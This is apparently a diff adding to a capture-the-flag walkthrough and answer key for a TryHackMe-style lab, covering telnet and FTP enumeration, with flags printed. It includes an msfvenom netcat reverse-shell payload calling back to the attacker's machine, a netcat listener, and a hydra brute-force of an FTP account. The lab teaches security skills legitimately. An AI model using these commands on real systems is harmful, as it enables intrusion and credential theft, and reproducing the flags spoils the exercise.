@@ -113,7 +113,7 @@ Run `sudo nmap -A -p 8012 IP` on the terminal.
 **No answer needed**
 
 ## Great! It's an open telnet connection! What welcome message do we receive?
-Run `telnet IP 8012` to get access to the backdor.
+Run `telnet IP 8012` to get access to the backdoor.
 **SKIDY'S BACKDOOR**
 
 ## Let's try executing some commands, do we get return on any input we enter into the telnet session? (Y/N)
@@ -127,6 +127,75 @@ Run `telnet IP 8012` to get access to the backdor.
 
 ## Now, use the command "ping [local THM ip] -c 1" through the telnet session to see if we're able to execute system commands. Do we receive any pings? Note, you need to preface this with .RUN (Y/N)
 **Y**
+
+## Great! This means that we are able to execute system commands AND that we are able to reach our local machine. Now let's have some fun!
+**No answer needed**
+
+## We're going to generate a reverse shell payload using msfvenom.This will generate and encode a netcat reverse shell for us. Here's our syntax:<br/>"msfvenom -p cmd/unix/reverse_netcat lhost=[local tun0 ip] lport=4444 R"<br/>-p = payload<br/>lhost = our local host IP address (this is your machine's IP address)<br/>lport = the port to listen on (this is the port on your machine)<br/>R = export the payload in raw format<br/>What word does the generated payload start with?
+**mkfifo**
+
+## Perfect. We're nearly there. Now all we need to do is start a netcat listener on our local machine. We do this using:<br/>"nc -lvp [listening port]"<br/>What would the command look like for the listening port we selected in our payload?
+**No answer needed**
+
+## Success! What is the contents of flag.txt?
+Run the commands given in the prior instructions. After the shell is established run `cat flag.txt` to get the flag:
+
+**THM{y0u_g0t_th3_t3ln3t_fl4g}**
+
+# Understanding FTP
+## What communications model does FTP use?
+**client-server**
+
+## What's the standard FTP port?
+**21**
+
+## How many modes of FTP connections are there?
+**2**
+
+# Enumerating FTP
+## Run an nmap scan of your choice.<br/>How many ports are open on the target machine?
+Run `nmap -A -p- IP`.
+**2**
+
+## What port is ftp running on?
+**21**
+
+## What variant of FTP is running on it?
+**vsftpd**
+
+## Great, now we know what type of FTP server we're dealing with we can check to see if we are able to login anonymously to the FTP server. We can do this using by typing "ftp [IP]" into the console, and entering "anonymous", and no password when prompted.</br>What is the name of the file in the anonymous FTP directory?
+**PUBLIC_NOTICE.txt**
+
+## What do we think a possible username could be?
+Run `ftp IP`, enter "Anonymous" as username and no password. Use `more PUBLIC_NOTICE.txt` to read the file.
+
+**mike**
+
+## Great! Now we've got details about the FTP server and, crucially, a possible username. Let's see what we can do with that...
+**No answer needed**
+
+# Exploiting FTP
+## What is the password for the user "mike"?
+Run `hydra -l mike -P /PATH/TO/WORDLIST IP ftp`. After a brief moment hydra should provide you with the password for mikes account.
+
+**password**
+
+## Bingo! Now, let's connect to the FTP server as this user using "ftp [IP]" and entering the credentials when prompted 
+**No answer needed**
+
+## What is ftp.txt?
+Run `ftp IP` enter "mike" as username and "password" as password. After you logged in use `more ftp.txt` to read the file.
+
+**THM{y0u_g0t_th3_ftp_fl4g}**
+
+# Expanding your Knowledge
+## Well done, you did it!
+**No answer needed**
+
+
+
+
+
 
 
 
